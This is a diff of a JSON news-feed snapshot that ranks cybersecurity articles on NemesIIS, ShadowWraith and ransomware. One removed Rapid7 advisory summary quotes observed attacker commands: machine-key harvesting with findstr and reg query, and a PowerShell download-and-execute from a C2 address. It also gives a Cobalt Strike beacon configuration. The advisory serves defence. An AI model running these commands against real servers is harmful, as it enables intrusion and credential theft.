@@ -1,8 +1,8 @@
 {
   "version": "cyberheatradar2-overview-v2-reconstructed",
-  "generated_at": "2026-12-12T10:04:54.657999+00:00",
-  "as_of": "2026-12-12T10:00:00+00:00",
-  "catalog_count": 32807,
+  "generated_at": "2026-12-12T11:04:43.786338+00:00",
+  "as_of": "2026-12-12T11:00:00+00:00",
+  "catalog_count": 32809,
   "definitions": {
     "latest": "Publishedの新しい順。Published同値はFirst Seenの新しい順。",
     "hottest": "直近30日Publishedの記事を現在Heatの高い順。",
@@ -10,6 +10,69 @@
     "persistent_hot": "Heat履歴3点以上・48時間以上のspanが揃った記事を対象に、各時点で上位10%を80%以上維持した記事。"
   },
   "latest": [
+    {
+      "ai_relevance": "primary",
+      "canonical_url": "https://thehackernews.com/2026/12/nemesiis-hackers-use-artex-ai-to-hunt.html",
+      "cves": [],
+      "document_form": "single_story",
+      "first_seen_at": "2026-12-12T19:37:46.133739+09:00",
+      "heat_score": 45.0,
+      "permalink_id": "article-url-483f937385b5f7fd4d1c8c23",
+      "primary_category": "ai_security",
+      "public_article_id": "url:483f937385b5f7fd4d1c8c23",
+      "public_tags": [
+        {
+          "color_family": "cyan",
+          "key": "ai_security",
+          "label": "AI Security"
+        }
+      ],
+      "published_at": "2026-12-12T19:10:06+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "material",
+      "seen_in_kev": false,
+      "source_class": "topic_rss",
+      "source_name": "The Hacker News",
+      "summary": "Attackers using the ARTEX AI framework searched for machine keys, database credentials, and other secrets on servers they had broken into via the NemesIIS flaw in classic ASP.NET, Microsoft said on Friday. On one server, the first command came about a second after the server compiled the attackers' code, and the searching ran for the next 21 minutes. The company does not say whether any of the",
+      "summary_excerpt": "Attackers using the ARTEX AI framework searched for machine keys, database credentials, and other secrets on servers they had broken into via the NemesIIS flaw in classic ASP.NET, Microsoft said on Friday. On one server, the first command came about a second after the server compiled the attackers' code, and the searching ran for the next 21 minutes. The company does not say whether any of the",
+      "threat_actors": [],
+      "title": "NemesIIS Hackers Use ARTEX AI to Hunt for ASP.NET Keys That Could Preserve Post-Patch Access"
+    },
+    {
+      "ai_relevance": "none",
+      "canonical_url": "https://thehackernews.com/2026/12/microsoft-details-shadowwraith-windows.html",
+      "cves": [],
+      "document_form": "single_story",
+      "first_seen_at": "2026-12-12T19:37:46.280908+09:00",
+      "heat_score": 65.0,
+      "permalink_id": "article-url-1522aea5f2ad1804d47fb366",
+      "primary_category": "threat_campaign",
+      "public_article_id": "url:1522aea5f2ad1804d47fb366",
+      "public_tags": [
+        {
+          "color_family": "red",
+          "key": "threat_campaign",
+          "label": "Campaign"
+        },
+        {
+          "color_family": "red",
+          "key": "malware",
+          "label": "Malware"
+        }
+      ],
+      "published_at": "2026-12-12T18:44:28+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": false,
+      "source_class": "topic_rss",
+      "source_name": "The Hacker News",
+      "summary": "Attackers suspected of belonging to Russia's Turla espionage group are using a Windows backdoor called ShadowWraith that compiles and runs C# source code sent by its operators in memory on an infected machine, Microsoft said yesterday. Because the code arrives from the operators, the backdoor's behavior is set after infection rather than being fixed in the file. The company's threat",
+      "summary_excerpt": "Attackers suspected of belonging to Russia's Turla espionage group are using a Windows backdoor called ShadowWraith that compiles and runs C# source code sent by its operators in memory on an infected machine, Microsoft said yesterday. Because the code arrives from the operators, the backdoor's behavior is set after infection rather than being fixed in the file. The company's threat",
+      "threat_actors": [
+        "Turla"
+      ],
+      "title": "Microsoft Details ShadowWraith Windows Backdoor That Compiles and Runs C# in Memory"
+    },
     {
       "ai_relevance": "primary",
       "canonical_url": "https://www.microsoft.com/en-us/security/blog/2026/12/11/beyond-patching-protecting-your-business-against-ai-enabled-attacks-like-artex/",
@@ -235,65 +298,6 @@
       "summary_excerpt": "Microsoftの.NET Frameworkに見つかった脆弱性の悪用が、公表直後から急速に広がっている。日米の公的機関は相次いで対応を呼び掛けた。更新プログラムの適用と併せて、企業は何を確認すべきか。",
       "threat_actors": [],
       "title": "Microsoft「.NET Framework」の脆弱性悪用が拡大　適用済みでも必要な確認とは"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://www.microsoft.com/en-us/security/blog/2026/12/11/critical-asp-net-iis-vulnerabilities-exploitation-mitigation-microsoft-defender-guidance/",
-      "cves": [
-        "CVE-2026-105519",
-        "CVE-2026-142748"
-      ],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-12T07:53:54.560486+09:00",
-      "heat_score": 67.5,
-      "permalink_id": "article-url-2db0cc67e94953b6f3d248ef",
-      "primary_category": "vulnerability",
-      "public_article_id": "url:2db0cc67e94953b6f3d248ef",
-      "public_tags": [
-        {
-          "color_family": "neutral",
-          "key": "vulnerability",
-          "label": "Vulnerability"
-        }
-      ],
-      "published_at": "2026-12-12T06:40:18+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "primary",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "Microsoft Security Blog",
-      "summary": "Microsoft is tracking active exploitation of CVE-2026-142748 (ASP.NET on .NET Framework) and CVE-2026-105519 (IIS). Learn how the attacks work and how to patch, investigate, and detect them with Microsoft Defender. The post Critical ASP.NET and IIS vulnerabilities: Exploitation, mitigation, and Microsoft guidance appeared first on Microsoft Security Blog .",
-      "summary_excerpt": "Microsoft is tracking active exploitation of CVE-2026-142748 (ASP.NET on .NET Framework) and CVE-2026-105519 (IIS). Learn how the attacks work and how to patch, investigate, and detect them with Microsoft Defender. The post Critical ASP.NET and IIS vulnerabilities: Exploitation, mitigation, and Microsoft guidance appeared first on Microsoft Security Blog .",
-      "threat_actors": [],
-      "title": "Critical ASP.NET and IIS vulnerabilities: Exploitation, mitigation, and Microsoft guidance"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://www.darkreading.com/threat-intelligence/police-take-down-chaos-ransomware-arrest-4",
-      "cves": [],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-12T06:52:35.522832+09:00",
-      "heat_score": 58.5,
-      "permalink_id": "article-url-86f65183bf9fd4b7354aa5de",
-      "primary_category": "ransomware",
-      "public_article_id": "url:86f65183bf9fd4b7354aa5de",
-      "public_tags": [
-        {
-          "color_family": "red",
-          "key": "ransomware",
-          "label": "Ransomware"
-        }
-      ],
-      "published_at": "2026-12-12T06:13:30+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "primary",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "Dark Reading",
-      "summary": "It's the group's second takedown in two years. This time authorities seized less money but managed to apprehend a handful of members.",
-      "summary_excerpt": "It's the group's second takedown in two years. This time authorities seized less money but managed to apprehend a handful of members.",
-      "threat_actors": [],
-      "title": "International Police Take Down Chaos Ransomware, Arrest 4"
     }
   ],
   "hottest": [
@@ -460,63 +464,38 @@
     },
     {
       "ai_relevance": "none",
-      "canonical_url": "https://www.securityweek.com/palo-alto-firewalls-targeted-via-newly-patched-saml-vulnerability/",
-      "cves": [
-        "CVE-2026-0342"
-      ],
+      "canonical_url": "https://thehackernews.com/2026/12/microsoft-details-shadowwraith-windows.html",
+      "cves": [],
       "document_form": "single_story",
-      "first_seen_at": "2026-12-11T19:52:04.789958+09:00",
-      "heat_score": 67.5,
-      "permalink_id": "article-url-d24086132230d1b12e2ca711",
-      "primary_category": "vulnerability",
-      "public_article_id": "url:d24086132230d1b12e2ca711",
+      "first_seen_at": "2026-12-12T19:37:46.280908+09:00",
+      "heat_score": 65.0,
+      "permalink_id": "article-url-1522aea5f2ad1804d47fb366",
+      "primary_category": "threat_campaign",
+      "public_article_id": "url:1522aea5f2ad1804d47fb366",
       "public_tags": [
         {
-          "color_family": "neutral",
-          "key": "vulnerability",
-          "label": "Vulnerability"
+          "color_family": "red",
+          "key": "threat_campaign",
+          "label": "Campaign"
+        },
+        {
+          "color_family": "red",
+          "key": "malware",
+          "label": "Malware"
         }
       ],
-      "published_at": "2026-12-11T19:42:05+09:00",
+      "published_at": "2026-12-12T18:44:28+09:00",
       "published_at_future_suppressed": false,
       "security_relevance": "primary",
       "seen_in_kev": false,
       "source_class": "topic_rss",
-      "source_name": "SecurityWeek",
-      "summary": "CVE-2026-0342 is an improper validation bug in PAN-OS’s SAML authentication that could lead to denial-of-service (DoS). The post Palo Alto Firewalls Targeted via Newly Patched SAML Vulnerability appeared first on SecurityWeek .",
-      "summary_excerpt": "CVE-2026-0342 is an improper validation bug in PAN-OS’s SAML authentication that could lead to denial-of-service (DoS). The post Palo Alto Firewalls Targeted via Newly Patched SAML Vulnerability appeared first on SecurityWeek .",
-      "threat_actors": [],
-      "title": "Palo Alto Firewalls Targeted via Newly Patched SAML Vulnerability"
-    },
-    {
-      "ai_relevance": "none",
-      "canonical_url": "https://www.helpnetsecurity.com/2026/12/11/microsoft-iis-cve-2026-105519-exploitation/",
-      "cves": [
-        "CVE-2026-105519"
+      "source_name": "The Hacker News",
+      "summary": "Attackers suspected of belonging to Russia's Turla espionage group are using a Windows backdoor called ShadowWraith that compiles and runs C# source code sent by its operators in memory on an infected machine, Microsoft said yesterday. Because the code arrives from the operators, the backdoor's behavior is set after infection rather than being fixed in the file. The company's threat",
+      "summary_excerpt": "Attackers suspected of belonging to Russia's Turla espionage group are using a Windows backdoor called ShadowWraith that compiles and runs C# source code sent by its operators in memory on an infected machine, Microsoft said yesterday. Because the code arrives from the operators, the backdoor's behavior is set after infection rather than being fixed in the file. The company's threat",
+      "threat_actors": [
+        "Turla"
       ],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-11T19:37:32.776657+09:00",
-      "heat_score": 67.5,
-      "permalink_id": "article-url-2db36b2ba0a762b68d1ca945",
-      "primary_category": "vulnerability",
-      "public_article_id": "url:2db36b2ba0a762b68d1ca945",
-      "public_tags": [
-        {
-          "color_family": "neutral",
-          "key": "vulnerability",
-          "label": "Vulnerability"
-        }
-      ],
-      "published_at": "2026-12-11T19:30:49+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "primary",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "Help Net Security",
-      "summary": "Admins who patched their Internet Information Services (IIS) servers against NemesIIS this week have another urgent update to install, because attackers are exploiting a separate IIS flaw that got an out-of-band fix on Thursday, Microsoft has warned. The vulnerability, CVE-2026-105519 (CVSS score 8.1), is a path equivalence bug that lets an unauthenticated attacker get around application access restrictions by sending a specially crafted request. “Depending on how an application is configured, exploitation could expose sensitive … More → The post Microsoft rushes out emergency patch for new exploited IIS vulnerability (CVE-2026-105519) appeared first on Help Net Security .",
-      "summary_excerpt": "Admins who patched their Internet Information Services (IIS) servers against NemesIIS this week have another urgent update to install, because attackers are exploiting a separate IIS flaw that got an out-of-band fix on Thursday, Microsoft has warned. The vulnerability, CVE-2026-105519 (CVSS score 8.1), is a path equivalence bug that lets an unauthenticated attacker get around application access restrictions by sending a specially crafted request. “Depending on how an application is configured, exploitation could expose sensitive … More → The post Microsoft rushes out emergency patch for new ex",
-      "threat_actors": [],
-      "title": "Microsoft rushes out emergency patch for new exploited IIS vulnerability (CVE-2026-105519)"
+      "title": "Microsoft Details ShadowWraith Windows Backdoor That Compiles and Runs C# in Memory"
     },
     {
       "ai_relevance": "none",
@@ -605,6 +584,34 @@
       "summary_excerpt": "It's the group's second takedown in two years. This time authorities seized less money but managed to apprehend a handful of members.",
       "threat_actors": [],
       "title": "International Police Take Down Chaos Ransomware, Arrest 4"
+    },
+    {
+      "ai_relevance": "none",
+      "canonical_url": "https://therecord.media/principal-investments-cyberattack-disruption-for-customers",
+      "cves": [],
+      "document_form": "single_story",
+      "first_seen_at": "2026-12-12T06:22:07.081220+09:00",
+      "heat_score": 58.5,
+      "permalink_id": "article-url-c5bbfe2ac31776aab85e6a33",
+      "primary_category": "threat_campaign",
+      "public_article_id": "url:c5bbfe2ac31776aab85e6a33",
+      "public_tags": [
+        {
+          "color_family": "red",
+          "key": "threat_campaign",
+          "label": "Campaign"
+        }
+      ],
+      "published_at": "2026-12-12T06:02:00+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": false,
+      "source_class": "topic_rss",
+      "source_name": "The Record",
+      "summary": "After pulling its customer-facing systems offline on December 3, Principal has spent more than a week trying to restore them.",
+      "summary_excerpt": "After pulling its customer-facing systems offline on December 3, Principal has spent more than a week trying to restore them.",
+      "threat_actors": [],
+      "title": "Cyberattack on investment giant Principal bars millions from accessing retirement accounts"
     }
   ],
   "rising": [],
@@ -671,36 +678,6 @@
     },
     {
       "ai_relevance": "none",
-      "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0338",
-      "cves": [
-        "CVE-2026-0338"
-      ],
-      "document_form": "single_story",
-      "first_seen_at": "2026-12-10T08:24:56.806281+09:00",
-      "heat_score": 54.0,
-      "permalink_id": "article-url-0cf5ce4848793d47df062a7e",
-      "primary_category": "vulnerability",
-      "public_article_id": "url:0cf5ce4848793d47df062a7e",
-      "public_tags": [
-        {
-          "color_family": "neutral",
-          "key": "vulnerability",
-          "label": "Vulnerability"
-        }
-      ],
-      "published_at": "2026-12-09T19:20:00+09:00",
-      "published_at_future_suppressed": false,
-      "security_relevance": "primary",
-      "seen_in_kev": false,
-      "source_class": "topic_rss",
-      "source_name": "Palo Alto Security Advisories",
-      "summary": null,
-      "summary_excerpt": null,
-      "threat_actors": [],
-      "title": "CVE-2026-0338 Idira PAM Self-Hosted - PVWA: Sensitive Information Disclosure in Deployment Logs (Severity: MEDIUM)"
-    },
-    {
-      "ai_relevance": "none",
       "canonical_url": "https://security.paloaltonetworks.com/CVE-2026-0340",
       "cves": [
         "CVE-2026-0340"
@@ -728,6 +705,36 @@
       "summary_excerpt": null,
       "threat_actors": [],
       "title": "CVE-2026-0340 Idira PAM Self-Hosted: Authenticated Remote Code Execution (Severity: MEDIUM)"
+    },
+    {
+      "ai_relevance": "none",
+      "canonical_url": "https://www.helpnetsecurity.com/2026/12/10/cve-2026-131530-cisco-email-gateway-exploitation/",
+      "cves": [
+        "CVE-2026-131530"
+      ],
+      "document_form": "single_story",
+      "first_seen_at": "2026-12-10T19:40:01.748872+09:00",
+      "heat_score": 54.0,
+      "permalink_id": "article-url-10bbbb4ed55e82097bf888ca",
+      "primary_category": "vulnerability",
+      "public_article_id": "url:10bbbb4ed55e82097bf888ca",
+      "public_tags": [
+        {
+          "color_family": "neutral",
+          "key": "vulnerability",
+          "label": "Vulnerability"
+        }
+      ],
+      "published_at": "2026-12-10T19:33:53+09:00",
+      "published_at_future_suppressed": false,
+      "security_relevance": "primary",
+      "seen_in_kev": false,
+      "source_class": "topic_rss",
+      "source_name": "Help Net Security",
+      "summary": "Attackers are exploiting a vulnerability (CVE-2026-131530) in Cisco Secure Email Gateway that lets them run commands as root by sending a specially crafted email through the appliance, Cisco has warned. CVE-2026-131530 stems from weak safeguards in the code that the Anti-Spam engine of Cisco AsyncOS, the software that powers Secure Email Gateway, uses to parse email headers. “This vulnerability is due to insufficient protections in the email headers parsing logic. An attacker could exploit this … More → The post Attackers exploit Cisco Secure Email Gateway flaw that enables root access (CVE-2026-131530) appeared first on Help Net Security .",
+      "summary_excerpt": "Attackers are exploiting a vulnerability (CVE-2026-131530) in Cisco Secure Email Gateway that lets them run commands as root by sending a specially crafted email through the appliance, Cisco has warned. CVE-2026-131530 stems from weak safeguards in the code that the Anti-Spam engine of Cisco AsyncOS, the software that powers Secure Email Gateway, uses to parse email headers. “This vulnerability is due to insufficient protections in the email headers parsing logic. An attacker could exploit this … More → The post Attackers exploit Cisco Secure Email Gateway flaw that enables root access (CVE-20",
+      "threat_actors": [],
+      "title": "Attackers exploit Cisco Secure Email Gateway flaw that enables root access (CVE-2026-131530)"
     },
     {
       "ai_relevance": "none",
@@ -881,43 +888,35 @@
     },
     {
       "ai_relevance": "none",
-      "canonical_url": "https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/",
+      "canonical_url": "https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/",
       "cves": [
-        "CVE-2026-142748"
+        "CVE-2026-105519",
+        "CVE-2026-142748",
+        "CVE-2026-145705"
       ],
       "document_form": "single_story",
-      "first_seen_at": "2026-12-09T21:10:04.667140+09:00",
+      "first_seen_at": "2026-12-10T09:22:38.705926+09:00",
       "heat_score": 54.0,
-      "permalink_id": "article-url-2b04be850cd075354cdcafcd",
+      "permalink_id": "article-url-2e140b33a2178cb58e5c7490",
       "primary_category": "vulnerability",
-      "public_article_id": "url:2b04be850cd075354cdcafcd",
+      "public_article_id": "url:2e140b33a2178cb58e5c7490",
       "public_tags": [
         {
           "color_family": "neutral",
           "key": "vulnerability",
           "label": "Vulnerability"
-        },
-        {
-          "color_family": "cyan",
-          "key": "agentic_security",
-          "label": "Agentic Security"
-        },
-        {
-          "color_family": "neutral",
-          "key": "cloud_security",
-          "label": "Cloud Security"
         }
       ],
-      "published_at": "2026-12-09T19:44:57+09:00",
+      "published_at": "2026-12-10T07:30:29+09:00",
       "published_at_future_suppressed": false,
       "security_relevance": "primary",
       "seen_in_kev": false,
       "source_class": "topic_rss",
-      "source_name": "Rapid7 Blog",
-      "summary": "Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states that exploitation had not been detected at the time of publication, but assesses future exploitation as more likely. On December 9, GreyNoise reported in-the-wild exploitation, while Previdian and watchTowr reported exploitation attempts. Searchlight Cyber released its full technical analysis after GreyNoise's observation and VulnCheck's publication of proof-of-concept (PoC) material . According to Microsoft , specially crafted characters in a request path can escape compiler directives in source generated during ASP.NET dynamic compilation, enabling unauthenticated remote code execution against vulnerable systems. Given the critical severity, unauthenticated network attack vector, public technical details, and reported exploitation, Rapid7 recommends applying Microsoft’s security updates on an emergency basis, outside of normal patch cycles, and investigating affected internet-facing systems for signs of compromise. On December 9, Rapid7 Intelligence’s Christiaan Beek and Douglas McKee went live to discuss the vulnerability, share what they’ve seen in customer environments, and offer actionable next steps. Watch the replay on LinkedIn here . Rapid7 observed exploitation At all impacted customers, Rapid7 observed the execution of enumeration commands to confirmation exploitation: cmd /c whoami&echo RCE:&set /a <8 digits>-1 cmd /c echo NEMESIIS-RCE:<token>-<HOST>$&whoami Rapid7 observed the threat actors target machine keys on the impacted servers to establish persistence after a patch. Rapid7 observed activity after the execution of the original enumeration commands wherein a request was sent to the target endpoint which was responsible for the enumeration and collection of ASP.NET machine keys, see sample command line below: C:\\Windows\\System32\\cmd.exe /c (echo NEMESIIStzfn900&findstr /s /i /c:machineKey C:\\WINDOWS\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\*.config&echo NEMESIIStzfn901&findstr /s /i /c:machineKey C:\\WINDOWS\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\*.config&echo NEMESIIStzfn902&whoami /user&echo NEMESIIStzfn903® query HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys /s) > C:\\WINDOWS\\TEMP\\o_yvsho6.txt 2>&1 The output file was retrieved and confirmed to hold data such as the SID of the compromised entity, along with the full AutoGenKeyV4 Machine key, which could be used for further exploitation/persistence within the target network. findstr /s /i /c:machineKey C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\*.config reg query HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys /s C:\\Windows\\TEMP\\o_<6 chars>.txt Cobalt Strike deployment In some environments, Rapid7 observed the threat actor execute PowerShell to initiate a connection to a remote server: (IEX ((new-object net.webclient).downloadstring('hxxp[://]38.33.137.165:30858/Wmdrb')) Rapid7 acquired the script and observed an obfuscated loader which is designed to execute a second stage PowerShell script in memory. Rapid7 acquired the second stage payload and determined it to be a shellcode runner - responsible for injecting a Cobalt Strike beacon into the following processes: spawnto_x86 - '%windir%\\\\syswow64\\\\svchost.exe -k wksvc' pawnto_x64 - '%windir%\\\\sysnative\\\\werfault.exe' Rapid7 determined this specific beacon communicates via POST requests to the Command and Control (C2) server: 38[.]33[.1]37[.]165/Swagger/Define/ver2/v4.01/cloud/XLNZ7 and GET requests to 38[.]33[.1]37[.]165/Swagger/Display/ver2/v9.26/cloud/2A8GE using the user agent Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6 . The full beacon configuration is available in the Indicators of Compromise (IOC) section of this blog post. Affected products Microsoft’s affected-product matrix includes the following .NET Framework branches, depending on the underlying Windows release: Microsoft .NET Framework 3.5 Microsoft .NET Framework 4.6.2 , 4.7 , 4.7.1 , and 4.7.2 Microsoft .NET Framework 4.8 Microsoft .NET Framework 4.8.1 The supported operating systems listed by Microsoft include Windows 10 versions 1607 , 1809 , 21H2 , and 22H2 ; Windows 11 versions 23H2 , 24H2 , 25H2 , 26H1 , and 26H2 ; and Windows Server 2016 , 2019 , 2022 , and 2025 . An affected .NET Framework version alone does not establish remote reachability; the application must use ASP.NET runtime compilation. Mitigation guidance Microsoft released security updates for CVE-2026-142748 on December 8. Organizations should install the applicable .NET Framework security update on affected Windows and Windows Server systems, then restart those systems. Organizations using third-party ASP.NET-based applications should also obtain an application version that includes the security fix where the vendor supplies one. The applicable update depends on the exact Windows release and installed .NET Framework combination. The following table summarizes Microsoft’s Windows Server update matrix: Windows Server release .NET Framework versions Security update Fixed builds Windows Server 2016 3.5 and 4.6.2 / 4.7 / 4.7.1 / 4.7.2 KB5134786 2.0.50727.8990 and 4.7.4152.0 Windows Server 2016 4.8 KB5137295 4.8.4813.0 Windows Server 2019 3.5 and 4.6.2 / 4.7 / 4.7.1 / 4.7.2 KB5137290 2.0.50727.9077 and 4.7.4152.0 Windows Server 2019 3.5 and 4.8 KB5137289 2.0.50727.9077 and 4.8.4813.0 Windows Server 2022 3.5 and 4.8 KB5137287 2.0.50727.9192 and 4.8.4813.0 Windows Server 2022 3.5 and 4.8.1 KB5137284 2.0.50727.9192 and 4.8.9366.0 Windows Server 2025 3.5 and 4.8.1 KB5137282 2.0.50727.9192 and 4.8.9366.0 Organizations should use Microsoft’s advisory to select updates for Windows client systems and any other affected combinations. Organizations unable to patch immediately should configure the custom rules in Microsoft’s Azure Web Application Firewall guidance for their Azure Front Door, Azure Application Gateway, or Application Gateway for Containers deployment. Select the instructions matching the service and ruleset version. These rules target known exploitation patterns and provide supplementary protection while security updates are deployed; they are not a substitute for patching. For the latest affected-product matrix, security updates, and remediation guidance, refer to Microsoft’s security advisory . Rapid7 customers Exposure Command, Vulnerability Management, and Nexpose Exposure Command, Vulnerability Management, and Nexpose customers can assess exposure to CVE-2026-142748 with authenticated vulnerability checks available in the December 8, 2026 content release. Intelligence Hub Customers leveraging Rapid7’s Intelligence Hub can access Suricata and Sigma detection rules for CVE-2026-142748. InsightIDR and Managed Detection and Response InsightIDR and Managed Detection and Response customers have existing detection coverage through Rapid7's expansive library of detection rules . Rapid7 recommends installing the Insight Agent on all applicable hosts to ensure visibility into suspicious processes and proper detection coverage. The following detection rules are deployed and alerting on activity related to exploitation: Webshell - Discovery and User Enumeration Webshell - Commands Launched by Webserver Webshell - IIS Spawns CMD For Reconnaissance Indicators of compromise IP addresses Threat actor source IP addresses: 38.107.226[.]234 23.166.88[.]228 68.168.29[.]23 67.220.72[.]79 23.166.88[.]28 38.114.120[.]119 38.91.106[.]108 38.75.137[.]171 68.168.29[.]21 23.166.88[.]129 169.197.142[.]15 67.220.73[.]34 38.143.66[.]60 67.220.85[.]202 68.164.5[.]119 38.91.107[.]112 91.224.92[.]155 211.167.49[.]15 104.248.167[.]239 64.227.29[.]56 Cobalt Strike beacon C2: 38.33.137[.]165 Cobalt Strike config Beacon Version: Cobalt Strike 4.4 Payload Type: windows-beacon_http-reverse_http License ID: 987654321 [C2 & Network] Server: 38.33.137[.]165 Port: 21053 GET URI: /Swagger/Display/ver2/v9.26/cloud/2A8GE POST URI: /Swagger/Define/ver2/v4.01/cloud/XLNZ7 User-Agent: Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6 Sleep / Jitter: 3000ms (18% jitter) Max Get Size: 16777854 Proxy Type: 2 (IE settings) [HTTP Traffic Artifacts] GET Headers: Accept: application/xhtml+xml, image/*, application/xml Accept-Language: sv-fi Accept-Encoding: gzip, * Cookie: 8VN_9UCLRGUJLNXY5V9DBPGQ9GRK18AKHEBY=<XOR + NetBIOS uppercase Metadata> POST Headers: Accept: application/json, application/xhtml+xml, application/xml Accept-Language: it Accept-Encoding: identity, br POST Parameter: _SAGVRQVD=<XOR + Base64URL SessionId> [Host & Injection Behavior] SpawnTo (x64): %windir%\\sysnative\\werfault.exe SpawnTo (x86): %windir%\\syswow64\\svchost.exe -k wksvc Inject Perms: PAGE_READWRITE (initial) -> PAGE_EXECUTE_READ (final) Inject Method: NtMapViewOfSection + RtlUserThreadStart / LoadLibraryA Stage Cleanup: Enabled (bStageCleanup = 1) File hashes Wmdrb Sha256: 49802358d111c1e28a9919f50cc3e42f146381ec27bf3135c32035866ff3f377 Sha1: 184c24db0ae29cc0411c4e69675a94f40c16c224 MD5: 46c4c75c8187157b3ba1fdfa649a0ed0 User Agents Nemesiis-cve-2026-142748-weaponized NemesIIS-PoC NemesIIS-Killworld-Go/1.0 NemesIIS-Key-Go/1.0 Updates December 9, 2026 : Initial publication. December 9, 2026 : Added Intelligence Hub coverage. December 9, 2026 : Added the Rapid7 observed exploitation and Indicators of compromise section, added InsightIDR and Managed Detection and Response coverage. December 9, 2026 : Updated Overview section to reflect CVE addition to CISA KEV. December 11, 2026 : Updated IOCs with new IPs and User Agents. December 11, 2026 : Corrected an IOC, changing 67.220.7[.]79 to become 67.220.72[.]79 . December 11, 2026 : Added a link to Rapid7’s blog on Exploit-Agnostic WebShell Detections.",
-      "summary_excerpt": "Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. Th",
+      "source_name": "Unit 42 Research",
+      "summary": "Analysis of Microsoft IIS flaws CVE-2026-142748 (NemesIIS), CVE-2026-145705 (IIS2Bleed) and CVE-2026-105519. Read the analysis and patching guidance. The post NemesIIS: Critical Unauthenticated Vulnerabilities in Microsoft IIS, ASP.NET Actively Exploited (Updated Dec 11) appeared first on Unit 42 .",
+      "summary_excerpt": "Analysis of Microsoft IIS flaws CVE-2026-142748 (NemesIIS), CVE-2026-145705 (IIS2Bleed) and CVE-2026-105519. Read the analysis and patching guidance. The post NemesIIS: Critical Unauthenticated Vulnerabilities in Microsoft IIS, ASP.NET Actively Exploited (Updated Dec 11) appeared first on Unit 42 .",
       "threat_actors": [],
-      "title": "NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework"
+      "title": "NemesIIS: Critical Unauthenticated Vulnerabilities in Microsoft IIS, ASP.NET Actively Exploited (Updated Dec 11)"
     }
   ],
   "timeseries_status": {
@@ -938,32 +937,32 @@
     }
   },
   "ticker_items": [
-    "【LATEST #1】Beyond patching: Protecting your business against AI-enabled attacks like ARTEX",
+    "【LATEST #1】NemesIIS Hackers Use ARTEX AI to Hunt for ASP.NET Keys That Could Preserve Post-Patch Access",
     "【HOTTEST #1 / Heat 67.5】Critical ASP.NET and IIS vulnerabilities: Exploitation, mitigation, and Microsoft guidance",
-    "【LATEST #2】「Windows」に緊急セキュリティパッチ、米主要機関では12月13日までに適用義務",
+    "【LATEST #2】Microsoft Details ShadowWraith Windows Backdoor That Compiles and Runs C# in Memory",
     "【HOTTEST #2 / Heat 67.5】Hackers Exploit Critical Vite Flaw to Deploy Havoc via Shellcode Hidden in Battery Chemistry Data",
-    "【LATEST #3】Trump memo stresses unmet cyber defenses amid AI-fueled attack surge",
+    "【LATEST #3】Beyond patching: Protecting your business against AI-enabled attacks like ARTEX",
     "【HOTTEST #3 / Heat 67.5】Exploit-Agnostic WebShell Detections: How Rapid7 Caught NemesIIS (CVE-2026-142748) on Day Zero",
-    "【LATEST #4】Zotero MCP Server Compromise Delivers Malfunctioning Windows and macOS Malware",
+    "【LATEST #4】「Windows」に緊急セキュリティパッチ、米主要機関では12月13日までに適用義務",
     "【HOTTEST #4 / Heat 67.5】Preventing Active NemesIIS (CVE-2026-142748) Exploitation with the Wiz Runtime Sensor",
-    "【LATEST #5】Trump memo directs agencies to improve security with AI ‘wherever possible’",
+    "【LATEST #5】Trump memo stresses unmet cyber defenses amid AI-fueled attack surge",
     "【HOTTEST #5 / Heat 67.5】CISA Adds One Known Exploited Vulnerability to Catalog"
   ],
   "heat_history_evidence": {
     "source": "observed_hourly_news_gui_snapshots",
-    "first_as_of": "2026-12-09T10:00:00+00:00",
-    "last_as_of": "2026-12-12T10:00:00+00:00",
